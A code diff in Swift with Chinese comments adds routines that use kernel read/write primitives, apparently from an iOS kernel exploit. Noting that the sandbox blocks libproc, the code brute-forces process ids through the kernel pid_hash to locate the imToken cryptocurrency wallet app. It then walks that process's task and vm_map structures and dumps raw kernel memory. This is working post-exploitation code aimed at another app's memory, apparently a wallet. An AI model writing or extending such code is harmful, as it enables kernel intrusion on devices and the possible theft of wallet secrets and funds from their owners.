@@ -40,14 +40,43 @@ enum HZMem {
         return found
     }
 
+    /// libproc 被沙盒挡住（proc_listpids 返回 0）时的 fallback：
+    /// 用 krw 的 pid_hash 逐个 pid 解析 proc，读布局给出的 proc_name 偏移比对 imToken
+    static func bruteFindPid(log: (String) -> Void) -> pid_t {
+        let nameOff: UInt64 = UInt64(RCDemoCurrentLayout()?.pointee.proc_name ?? 0x55c)
+        log(String(format: "HZMem: brute scan pid 1..2500, layout proc_name offset=0x%llx", nameOff))
+        for pid in 1...2500 {
+            var proc: UInt64 = 0
+            if RCDemoResolveProcByPID(pid, &proc), proc != 0 {
+                var buf = [CChar](repeating: 0, count: 33)
+                let rc = krw_kreadbuf(proc + nameOff, &buf, 32)
+                if rc == 0 {
+                    let nm = String(cString: buf)
+                    let l = nm.lowercased()
+                    if l.contains("imtoken") || l.contains("im.token") || l.contains("im token") {
+                        log("HZMem: brute found pid=\(pid) proc=\(proc) name=\(nm)")
+                        return pid
+                    }
+                }
+            }
+            if pid % 250 == 0 { log("HZMem: brute scanned up to pid \(pid)") }
+        }
+        return -1
+    }
+
     /// 只读：imToken pid → proc → proc_ro → task → vm_map → 头部 / 条目
     static func run(log: (String) -> Void) -> String {
         var out: [String] = []
         func emit(_ s: String) { out.append(s); log(s) }
 
-        let pid = findPid(named: "imtoken")
+        var pid = findPid(named: "imtoken")
         emit("HZMem: imToken pid = \(pid)")
         emit("HZMem diag: " + lastDiag)
+        if pid <= 0 {
+            emit("HZMem: libproc 被挡 → 用 krw pid_hash 扫 pid 1..2500 找 imToken…")
+            pid = bruteFindPid(log: emit)
+            emit("HZMem: brute imToken pid = \(pid)")
+        }
         guard pid > 0 else { return out.joined(separator: "\n") }
 
         var proc: UInt64 = 0
@@ -74,6 +103,15 @@ enum HZMem {
         let map = e == 0 ? RCDemoPointerForAccess(mapRaw) : 0
         emit(String(format: "HZMem: map=0x%016llx rc=%d", map, e))
         guard map != 0 else { return out.joined(separator: "\n") }
+
+        // 把 vm_map 前 0x60 字节原样导出（12 个 qword），用来核对 hdr/links/nentries 的真实偏移
+        var mapDump = [UInt64](repeating: 0, count: 12)
+        if krw_kreadbuf(map, &mapDump, 0x60) == 0 {
+            let q = mapDump.enumerated().map { String(format: "+%02x=0x%016llx", $0.offset * 8, $0.element) }.joined(separator: " ")
+            emit("HZMem: map dump " + q)
+        } else {
+            emit("HZMem: map dump failed")
+        }
 
         // vm_map.hdr at map+0x10 ; hdr.links.next at hdr+0x8 ; hdr.nentries at hdr+0x20
         var hdrNext: UInt64 = 0
